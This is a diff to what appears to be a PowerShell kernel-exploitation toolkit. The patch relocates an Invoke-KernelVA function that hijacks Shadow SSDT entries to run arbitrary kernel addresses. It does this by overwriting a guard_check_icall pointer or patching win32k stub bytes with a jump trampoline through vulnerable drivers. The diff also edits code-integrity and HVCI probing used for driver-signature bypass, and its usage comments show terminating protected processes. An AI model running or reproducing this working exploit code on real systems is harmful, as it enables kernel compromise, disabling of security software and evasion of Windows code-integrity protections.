@@ -220,6 +220,10 @@ Start-Sleep -Seconds 1
 Invoke-SsdtNtCallHijack -Function PsTerminateProcess -Values @($eProc, 0L, 0L)
 Terminate-SystemProcess -ProcessID $PROCID -DriverName BdApiUtil
 Terminate-KernelProcess -ProcID $PROCID    -Driver d591004
+
+$base = Get-KernelBaseAddress
+$hvci = Resolve-SymbolFromPdb -FunctionName PiIsHVCIEnabled
+[Bool](Invoke-KernelVA -TargetVA ([IntPtr]::Add($base, $hvci)) -ReturnMode Int32)
 #>
 
 # Elevate Process
@@ -5757,26 +5761,28 @@ Function Get-ObRegisterCallback {
 }
 #endregion
 #region DSE
-# Resolve-SymbolFromFile <> based on PowerSploit 3.0.0.0
-# https://www.powershellgallery.com/packages/PowerSploit/3.0.0.0
-# https://www.powershellgallery.com/packages/PowerSploit/1.0.0.0/Content/PETools%5CGet-PEHeader.ps1
+# In >>>
+# *** NTOSKRNL.exe
+# Internal PDB --> PiIsHVCIEnabled --> NtQuerySystemInformation, 0x67 Case --> [Value & 0x400]
+# NtQuerySystemInformation -> 0x67 -> Size 8 [Uint32, Uint32]
+# SeCodeIntegrityQueryInformation
+# *** CI.DLL
+# __int64 __fastcall CiQueryInformation(_DWORD *a1, unsigned int a2, char a3, _DWORD *a4)
+
+# Out >>>
+# https://www.geoffchappell.com/studies/windows/km/ntoskrnl/api/ex/sysinfo/codeintegrity.htm
+# https://learn.microsoft.com/en-us/windows/win32/api/winternl/nf-winternl-ntquerysysteminformation
+
 enum CodeIntegrityOptions {
-    None                            = 0x0000
-    Enabled                         = 0x0002
-    TestSign                        = 0x0004
-    UmciEnabled                     = 0x0008
-    UmciAuditModeEnabled            = 0x0010
-    UmciExclusionPathsEnabled       = 0x0020
-    TestBuild                       = 0x0040
-    PreproductionBuild              = 0x0080
-    DebugModeEnabled                = 0x0100
-    FlightBuild                     = 0x0200
-    FlightingEnabled                = 0x0400
-    HvciKmciEnabled                 = 0x0800
-    HvciKmciAuditModeEnabled        = 0x1000
-    HvciKmciStrictModeEnabled       = 0x2000
-    HvciIumEnabled                  = 0x4000
-    WhqlEnforcementEnabled          = 0x8000
+    None                        = 0x0000
+    Enabled                     = 0x0002
+    TestSign                    = 0x0008
+    AllowDebugWithEnabled       = 0x0010
+    HvciIumEnabled              = 0x4000
+    HvciKmciEnabled             = 0x8000
+    HvciKmciStrictModeEnabled   = 0x10000
+    CiOptions_0x200000          = 0x200000
+    CiOptions_0x800000          = 0x800000
 }
 function Get-gCiOptionsAddress {
     param (
@@ -6013,207 +6019,6 @@ function Invoke-SeValidateImageHeaderHook {
             $global:CallbackAddress = $null
             
             Write-Host "Hook successfully removed and memory restored." -ForegroundColor Yellow
-        }
-    }
-}
-Function Invoke-KernelVA {
-    param (
-        [Parameter(Mandatory = $true)]
-        [Int64]$TargetVA,
-        [object[]]$Values = $null,
-        [ValidateSet("Int8", "Int32", "Int64")]
-        [string]$ReturnMode = "Int64",
-        [string]$Hook = "NtUserBuildHwndList"
-    )
-
-    # ntuser.h
-    # https://github.com/DynamoRIO/drmemory/blob/master/wininc/ntuser.h
-
-    $ParamCount = if ($Values -eq $null) { 0 } else { $Values.Length }
-    switch ($ParamCount) {
-        0  { $Hook = "NtUserGetCaretBlinkTime"         }  # 0 params  # almost never queried
-        1  { $Hook = "NtGdiPathToRegion"               }  # 1 param   # legacy GDI, rare
-        2  { $Hook = "NtUserGetPriorityClipboardFormat"}  # 2 params  # legacy clipboard
-        3  { $Hook = "NtUserGetClipboardFormatName"    }  # 3 params  # rarely hit
-        4  { $Hook = "NtUserMapVirtualKeyEx"           }  # 4 params  # rarely direct-called
-        5  { $Hook = "NtUserGetMouseMovePointsEx"      }  # 5 params  # almost dead API
-        6  { $Hook = "NtGdiAngleArc"                   }  # 6 params  # legacy GDI
-        7  { $Hook = "NtUserToUnicodeEx"               }  # 7 params  # keep, quiet enough
-        8  { $Hook = "NtUserScrollWindowEx"            }  # 8 params  # rarely direct syscall
-        9  { $Hook = "NtGdiGetDIBitsInternal"          }  # 9 params  # rare direct call
-        10 { $Hook = "NtGdiArcInternal"                }  # 10 params # legacy GDI arc
-        11 { $Hook = "NtGdiPlgBlt"                     }  # 11 params # essentially dead
-        12 { $Hook = "NtGdiStretchBlt"                 }  # 12 params # nobody calls NtGdi directly
-    }
-
-    # Shadow SSDT Hijacking - Call arbitrary kernel VA via Shadow SSDT callback
-    # Forked from Invoke-SsdtShadowCallHijack to accept raw VA instead of function name
-
-    $TargetAddress = [IntPtr]$TargetVA
-    $AddressBytes  = [System.BitConverter]::GetBytes([Int64]$TargetVA)
-
-    $osBuild = [Marshal]::ReadInt32(0x7FFE0000, 0x260)
-    $osBuild = (Get-ItemProperty "HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion").CurrentBuild
-    if ($osBuild -ge 22000) {
-        try {
-            Resolve-SymbolFromPdb -BinaryPath C:\Windows\System32\win32kbase.sys -FunctionName guard_check_icall | Out-Null
-        } catch {
-            throw "guard_check_icall not found, cant find any hope"
-        }
-    }
-
-    $Data    = Resolve-SymbolFromFile -DllName win32u.dll -FunctionName $Hook | select -ExpandProperty Bytes
-    $SysCall = [System.BitConverter]::ToInt32($Data, 4)
-
-    $KerBase = Get-KernelBaseAddress
-    $RVA     = Resolve-SymbolFromPdb -FunctionName KeServiceDescriptorTableShadow
-    $TableAddress = [IntPtr]::Add($KerBase, $RVA)
-
-    # Extract the Index and the Selector
-    $Selector  = ($SysCall -shr 12) -band 0xF # The '1'    in 0x1021
-    $Index     = $SysCall -band 0xFFF         # The '0x21' in 0x1021
-
-    # Descriptor 0 = System Service Table (ntoskrnl)
-    # Descriptor 1 = Shadow Table (win32k)
-    # Each descriptor is 0x20 bytes (0n32 decimal)
-    $DescriptorBase = $TableAddress.ToInt64() + ($Selector * 0x20)
-
-    # Extract the Rest ..
-    $ShadowTableBase = Read-VirtualAddress -VA $DescriptorBase -AsLong
-    $EntryAddress = $ShadowTableBase + ($Index * 4)
-    $EncodedEntry = Read-VirtualAddress -VA $EntryAddress -AsInt
-
-    if ($osBuild -ge 22000) {
-        $wBase   = Resolve-DriverAddress -DriverName win32kbase.sys
-        $RtRVA   = Resolve-SymbolFromPdb -BinaryPath C:\Windows\System32\win32kbase.sys -FunctionName guard_check_icall
-        $Address = [IntPtr]::Add($wBase, $RtRVA)
-    } else {
-        $RVA      = Resolve-SymbolFromFile -DllName win32k.sys -FunctionName __win32kstub_NtUserGetClipCursor | select -ExpandProperty RVA
-        $Win32    = Resolve-DriverAddress  -DriverName win32k.sys
-        $Address  = [IntPtr]::Add($Win32, $RVA)
-    }
-
-    $TotalParams     = if ($null -ne $Values ) { $Values.Count    } else { 0 }
-    $StackParams     = if ($TotalParams -gt 4) { $TotalParams - 4 } else { 0 }
-    try {
-        $NewEncodedEntry = [int32]((($Address - $ShadowTableBase) -shl 4) -bor $StackParams)
-    } catch {
-        Write-Error "Shadow space exhausted. Reboot to reshuffle KASLR."
-        return
-    }
-
-    if ($osBuild -ge 22000) {
-
-        $Index    = -1
-        $Pattern  = @(0x48, 0x8B, 0x05)
-        $Data     = Read-VirtualAddress -VA $Address -BlockSize 0x28
-
-        for ($i = 0; $i -le ($Data.Length - 4); $i++) {
-            if ($Data[$i] -eq 0x48 -and $Data[$i+1] -eq 0x8B -and $Data[$i+2] -eq 0x05) {
-                $Index = $i
-                break
-            }
-        }
-
-        if ($Index -ne -1) {
-            # The 4-byte displacement immediately follows the 3-byte opcode
-            $DispIndex = $Index + 3
-            $Displacement = [System.BitConverter]::ToInt32($Data, $DispIndex)
-
-            # The instruction length for mov rax, [rip+disp32] is 7 bytes (3 opcode + 4 disp)
-            # RIP points to the instruction *after* this one
-            $InstructionLength = 7
-            $NextInstructionVA = [IntPtr]::Add($Address, $Index + $InstructionLength)
-            $TargetPointerVA   = [IntPtr]::Add($NextInstructionVA, $Displacement)
-        } else {
-            throw "Could not found Address"
-        }
-
-        # --- VA path: use $TargetAddress directly (no PDB resolution) ---
-
-        $OrigionalValue = 0L
-        $BindObj = Bind-KernelAddress -VA $TargetPointerVA
-        if ($BindObj -ne $null) {
-            $TmpAddr = [IntPtr]::Add($BindObj.BaseVA, $BindObj.ByteOffset)
-            $OrigionalValue = [marshal]::ReadInt64($TmpAddr)
-            [marshal]::Copy($AddressBytes, 0, $TmpAddr, 8)
-            Bind-KernelAddress -Package $BindObj -Release
-        }
-
-        $State = Get-RecoveryState -RegPath "HKCU:\Software\StateRecoveryManager3"
-        if ($State.RecoverFlag) {
-            $OrigionalValue = [Int64]::Parse($State.Value)
-            Write-Warning "OrigionalValue ($OrigionalValue) Recovered After ISE Crash"
-        }
-        Set-RecoveryState -RegPath "HKCU:\Software\StateRecoveryManager3" -Value $OrigionalValue -Status "Pending"
-
-    } else {
-
-        # --- VA path: use $TargetAddress directly (no PDB resolution) ---
-        $InstructionPrefix = [Byte[]] @(0x48, 0xB8)
-        $InstructionEnd    = [Byte[]] @(0xFF, 0xE0)
-        $FinalInstruction  = $InstructionPrefix + $AddressBytes + $InstructionEnd
-
-        $backupArray = New-Object byte[] 16
-        $AddrBytes2 = [System.BitConverter]::GetBytes([int64]$Address)
-        $UnsignedAddress = [System.BitConverter]::ToUInt64($AddrBytes2, 0)
-        $ProcID = (Get-Process -Name explorer).Id
-
-        $AddressPa = Resolve-DirectoryTable -VA $UnsignedAddress -ProcessID $ProcID
-        if ($AddressPa -eq $null -or $AddressPa -eq 0) {
-            throw "Fail to Get PA Address"
-        }
-
-        $va = Map-VirtualAddress -PA $AddressPa -BlockSize 16 -DriverName ktapi
-        if ($null -ne $va -and $va -ne 0L) {
-            $Address = try { [IntPtr]$va } catch { [IntPtr]$va.MappedAddress }
-            [Marshal]::Copy($Address, $BackupArray, 0, $BackupArray.Length)
-            [marshal]::Copy($FinalInstruction, 0, $Address, $FinalInstruction.Length)
-
-            Unmap-VirtualAddress -MappedAddress $va -DriverName ktapi | Out-Null
-        } else {
-            $backupArray = $null
-        }
-    }
-
-    $MapObj = Map-KernelMemory -VA $EntryAddress -Size 4 -Mode gibepext -CacheType MmCached
-    if ($MapObj -and $MapObj.MappedAddress -ne 0) {
-        Write-VirtualAddress -VA $MapObj.MappedAddress -Int $NewEncodedEntry | Out-Null
-        Free-IntPtr -handle $MapObj.Device -Method NtHandle
-    }
-
-    try {
-        if ($ReturnMode -eq "Int64") {
-            $Res = Invoke-UnmanagedMethod -Dll win32u -Function $Hook -Values $values -Return int64
-        } elseif ($ReturnMode -eq "Int32") {
-            $Res = Invoke-UnmanagedMethod -Dll win32u -Function $Hook -Values $values -Return int32
-        } else {
-            $Res = Invoke-UnmanagedMethod -Dll win32u -Function $Hook -Values $values -Return byte
-        }
-        return $Res
-    }
-    finally {
-        $MapObj = Map-KernelMemory -VA $EntryAddress -Size 4 -Mode gibepext -CacheType MmCached
-        if ($MapObj -and $MapObj.MappedAddress -ne 0) {
-            Write-VirtualAddress -VA $MapObj.MappedAddress -Int $EncodedEntry | Out-Null
-            Free-IntPtr -handle $MapObj.Device -Method NtHandle
-        }
-
-        if ($osBuild -ge 22000) {
-            $BindObj = Bind-KernelAddress -VA $TargetPointerVA
-            if ($BindObj -ne $null) {
-                $TmpAddr = [IntPtr]::Add($BindObj.BaseVA, $BindObj.ByteOffset)
-                [marshal]::WriteInt64($TmpAddr, $OrigionalValue)
-                Bind-KernelAddress -Package $BindObj -Release
-                Set-RecoveryState -RegPath "HKCU:\Software\StateRecoveryManager3" -Status Succeed
-            }
-        } elseif ($backupArray) {
-            $va = Map-VirtualAddress -PA $AddressPa -BlockSize 16 -DriverName ktapi
-            if ($null -ne $va -and $va -ne 0L) {
-                $Address = try { [IntPtr]$va } catch { [IntPtr]$va.MappedAddress }
-                [marshal]::Copy($backupArray, 0, $Address, $backupArray.Length)
-                Unmap-VirtualAddress -MappedAddress $va -DriverName ktapi | Out-Null
-            }
         }
     }
 }
@@ -6917,6 +6722,9 @@ function Resolve-SymbolFromHandle {
     return $RVA
 }
 # RVA From LOCAL File
+# Resolve-SymbolFromFile <> based on PowerSploit 3.0.0.0
+# https://www.powershellgallery.com/packages/PowerSploit/3.0.0.0
+# https://www.powershellgallery.com/packages/PowerSploit/1.0.0.0/Content/PETools%5CGet-PEHeader.ps1
 function Resolve-SymbolFromFile {
     [CmdletBinding()]
     param (
@@ -8442,6 +8250,208 @@ Function Set-RecoveryState {
     
     if ($null -ne $Value) {
         $null = New-ItemProperty -Path $RegPath -Name $ValueName -Value $Value -PropertyType String -Force
+    }
+}
+# Pure VA Invoker.
+Function Invoke-KernelVA {
+    param (
+        [Parameter(Mandatory = $true)]
+        [Int64]$TargetVA,
+        [object[]]$Values = $null,
+        [ValidateSet("Int8", "Int32", "Int64")]
+        [string]$ReturnMode = "Int64",
+        [string]$Hook = "NtUserBuildHwndList"
+    )
+
+    # ntuser.h
+    # https://github.com/DynamoRIO/drmemory/blob/master/wininc/ntuser.h
+
+    $ParamCount = if ($Values -eq $null) { 0 } else { $Values.Length }
+    switch ($ParamCount) {
+        0  { $Hook = "NtUserGetCaretBlinkTime"         }  # 0 params  # almost never queried
+        1  { $Hook = "NtGdiPathToRegion"               }  # 1 param   # legacy GDI, rare
+        2  { $Hook = "NtUserGetPriorityClipboardFormat"}  # 2 params  # legacy clipboard
+        3  { $Hook = "NtUserGetClipboardFormatName"    }  # 3 params  # rarely hit
+        4  { $Hook = "NtUserMapVirtualKeyEx"           }  # 4 params  # rarely direct-called
+        5  { $Hook = "NtUserGetMouseMovePointsEx"      }  # 5 params  # almost dead API
+        6  { $Hook = "NtGdiAngleArc"                   }  # 6 params  # legacy GDI
+        7  { $Hook = "NtUserToUnicodeEx"               }  # 7 params  # keep, quiet enough
+        8  { $Hook = "NtUserScrollWindowEx"            }  # 8 params  # rarely direct syscall
+        9  { $Hook = "NtGdiGetDIBitsInternal"          }  # 9 params  # rare direct call
+        10 { $Hook = "NtGdiArcInternal"                }  # 10 params # legacy GDI arc
+        11 { $Hook = "NtGdiPlgBlt"                     }  # 11 params # essentially dead
+        12 { $Hook = "NtGdiStretchBlt"                 }  # 12 params # nobody calls NtGdi directly
+    }
+
+    # Shadow SSDT Hijacking - Call arbitrary kernel VA via Shadow SSDT callback
+    # Forked from Invoke-SsdtShadowCallHijack to accept raw VA instead of function name
+
+    $TargetAddress = [IntPtr]$TargetVA
+    $AddressBytes  = [System.BitConverter]::GetBytes([Int64]$TargetVA)
+
+    $osBuild = [Marshal]::ReadInt32(0x7FFE0000, 0x260)
+    $osBuild = (Get-ItemProperty "HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion").CurrentBuild
+    if ($osBuild -ge 22000) {
+        try {
+            Resolve-SymbolFromPdb -BinaryPath C:\Windows\System32\win32kbase.sys -FunctionName guard_check_icall | Out-Null
+        } catch {
+            throw "guard_check_icall not found, cant find any hope"
+        }
+    }
+
+    $Data    = Resolve-SymbolFromFile -DllName win32u.dll -FunctionName $Hook | select -ExpandProperty Bytes
+    $SysCall = [System.BitConverter]::ToInt32($Data, 4)
+
+    $KerBase = Get-KernelBaseAddress
+    $RVA     = Resolve-SymbolFromPdb -FunctionName KeServiceDescriptorTableShadow
+    $TableAddress = [IntPtr]::Add($KerBase, $RVA)
+
+    # Extract the Index and the Selector
+    $Selector  = ($SysCall -shr 12) -band 0xF # The '1'    in 0x1021
+    $Index     = $SysCall -band 0xFFF         # The '0x21' in 0x1021
+
+    # Descriptor 0 = System Service Table (ntoskrnl)
+    # Descriptor 1 = Shadow Table (win32k)
+    # Each descriptor is 0x20 bytes (0n32 decimal)
+    $DescriptorBase = $TableAddress.ToInt64() + ($Selector * 0x20)
+
+    # Extract the Rest ..
+    $ShadowTableBase = Read-VirtualAddress -VA $DescriptorBase -AsLong
+    $EntryAddress = $ShadowTableBase + ($Index * 4)
+    $EncodedEntry = Read-VirtualAddress -VA $EntryAddress -AsInt
+
+    if ($osBuild -ge 22000) {
+        $wBase   = Resolve-DriverAddress -DriverName win32kbase.sys
+        $RtRVA   = Resolve-SymbolFromPdb -BinaryPath C:\Windows\System32\win32kbase.sys -FunctionName guard_check_icall
+        $Address = [IntPtr]::Add($wBase, $RtRVA)
+    } else {
+        $RVA      = Resolve-SymbolFromFile -DllName win32k.sys -FunctionName __win32kstub_NtUserGetClipCursor | select -ExpandProperty RVA
+        $Win32    = Resolve-DriverAddress  -DriverName win32k.sys
+        $Address  = [IntPtr]::Add($Win32, $RVA)
+    }
+
+    $TotalParams     = if ($null -ne $Values ) { $Values.Count    } else { 0 }
+    $StackParams     = if ($TotalParams -gt 4) { $TotalParams - 4 } else { 0 }
+    try {
+        $NewEncodedEntry = [int32]((($Address - $ShadowTableBase) -shl 4) -bor $StackParams)
+    } catch {
+        Write-Error "Shadow space exhausted. Reboot to reshuffle KASLR."
+        return
+    }
+
+    if ($osBuild -ge 22000) {
+
+        $Index    = -1
+        $Pattern  = @(0x48, 0x8B, 0x05)
+        $Data     = Read-VirtualAddress -VA $Address -BlockSize 0x28
+
+        for ($i = 0; $i -le ($Data.Length - 4); $i++) {
+            if ($Data[$i] -eq 0x48 -and $Data[$i+1] -eq 0x8B -and $Data[$i+2] -eq 0x05) {
+                $Index = $i
+                break
+            }
+        }
+
+        if ($Index -ne -1) {
+            # The 4-byte displacement immediately follows the 3-byte opcode
+            $DispIndex = $Index + 3
+            $Displacement = [System.BitConverter]::ToInt32($Data, $DispIndex)
+
+            # The instruction length for mov rax, [rip+disp32] is 7 bytes (3 opcode + 4 disp)
+            # RIP points to the instruction *after* this one
+            $InstructionLength = 7
+            $NextInstructionVA = [IntPtr]::Add($Address, $Index + $InstructionLength)
+            $TargetPointerVA   = [IntPtr]::Add($NextInstructionVA, $Displacement)
+        } else {
+            throw "Could not found Address"
+        }
+
+        # --- VA path: use $TargetAddress directly (no PDB resolution) ---
+
+        $OrigionalValue = 0L
+        $BindObj = Bind-KernelAddress -VA $TargetPointerVA
+        if ($BindObj -ne $null) {
+            $TmpAddr = [IntPtr]::Add($BindObj.BaseVA, $BindObj.ByteOffset)
+            $OrigionalValue = [marshal]::ReadInt64($TmpAddr)
+            [marshal]::Copy($AddressBytes, 0, $TmpAddr, 8)
+            Bind-KernelAddress -Package $BindObj -Release
+        }
+
+        $State = Get-RecoveryState -RegPath "HKCU:\Software\StateRecoveryManager3"
+        if ($State.RecoverFlag) {
+            $OrigionalValue = [Int64]::Parse($State.Value)
+            Write-Warning "OrigionalValue ($OrigionalValue) Recovered After ISE Crash"
+        }
+        Set-RecoveryState -RegPath "HKCU:\Software\StateRecoveryManager3" -Value $OrigionalValue -Status "Pending"
+
+    } else {
+
+        # --- VA path: use $TargetAddress directly (no PDB resolution) ---
+        $InstructionPrefix = [Byte[]] @(0x48, 0xB8)
+        $InstructionEnd    = [Byte[]] @(0xFF, 0xE0)
+        $FinalInstruction  = $InstructionPrefix + $AddressBytes + $InstructionEnd
+
+        $backupArray = New-Object byte[] 16
+        $AddrBytes2 = [System.BitConverter]::GetBytes([int64]$Address)
+        $UnsignedAddress = [System.BitConverter]::ToUInt64($AddrBytes2, 0)
+        $ProcID = (Get-Process -Name explorer).Id
+
+        $AddressPa = Resolve-DirectoryTable -VA $UnsignedAddress -ProcessID $ProcID
+        if ($AddressPa -eq $null -or $AddressPa -eq 0) {
+            throw "Fail to Get PA Address"
+        }
+
+        $va = Map-VirtualAddress -PA $AddressPa -BlockSize 16 -DriverName ktapi
+        if ($null -ne $va -and $va -ne 0L) {
+            $Address = try { [IntPtr]$va } catch { [IntPtr]$va.MappedAddress }
+            [Marshal]::Copy($Address, $BackupArray, 0, $BackupArray.Length)
+            [marshal]::Copy($FinalInstruction, 0, $Address, $FinalInstruction.Length)
+
+            Unmap-VirtualAddress -MappedAddress $va -DriverName ktapi | Out-Null
+        } else {
+            $backupArray = $null
+        }
+    }
+
+    $MapObj = Map-KernelMemory -VA $EntryAddress -Size 4 -Mode gibepext -CacheType MmCached
+    if ($MapObj -and $MapObj.MappedAddress -ne 0) {
+        Write-VirtualAddress -VA $MapObj.MappedAddress -Int $NewEncodedEntry | Out-Null
+        Free-IntPtr -handle $MapObj.Device -Method NtHandle
+    }
+
+    try {
+        if ($ReturnMode -eq "Int64") {
+            $Res = Invoke-UnmanagedMethod -Dll win32u -Function $Hook -Values $values -Return int64
+        } elseif ($ReturnMode -eq "Int32") {
+            $Res = Invoke-UnmanagedMethod -Dll win32u -Function $Hook -Values $values -Return int32
+        } else {
+            $Res = Invoke-UnmanagedMethod -Dll win32u -Function $Hook -Values $values -Return byte
+        }
+        return $Res
+    }
+    finally {
+        $MapObj = Map-KernelMemory -VA $EntryAddress -Size 4 -Mode gibepext -CacheType MmCached
+        if ($MapObj -and $MapObj.MappedAddress -ne 0) {
+            Write-VirtualAddress -VA $MapObj.MappedAddress -Int $EncodedEntry | Out-Null
+            Free-IntPtr -handle $MapObj.Device -Method NtHandle
+        }
+
+        if ($osBuild -ge 22000) {
+            $BindObj = Bind-KernelAddress -VA $TargetPointerVA
+            if ($BindObj -ne $null) {
+                $TmpAddr = [IntPtr]::Add($BindObj.BaseVA, $BindObj.ByteOffset)
+                [marshal]::WriteInt64($TmpAddr, $OrigionalValue)
+                Bind-KernelAddress -Package $BindObj -Release
+                Set-RecoveryState -RegPath "HKCU:\Software\StateRecoveryManager3" -Status Succeed
+            }
+        } elseif ($backupArray) {
+            $va = Map-VirtualAddress -PA $AddressPa -BlockSize 16 -DriverName ktapi
+            if ($null -ne $va -and $va -ne 0L) {
+                $Address = try { [IntPtr]$va } catch { [IntPtr]$va.MappedAddress }
+                [marshal]::Copy($backupArray, 0, $Address, $backupArray.Length)
+                Unmap-VirtualAddress -MappedAddress $va -DriverName ktapi | Out-Null
+            }
+        }
     }
 }
 # Win32 Driver Hijack // W10 only
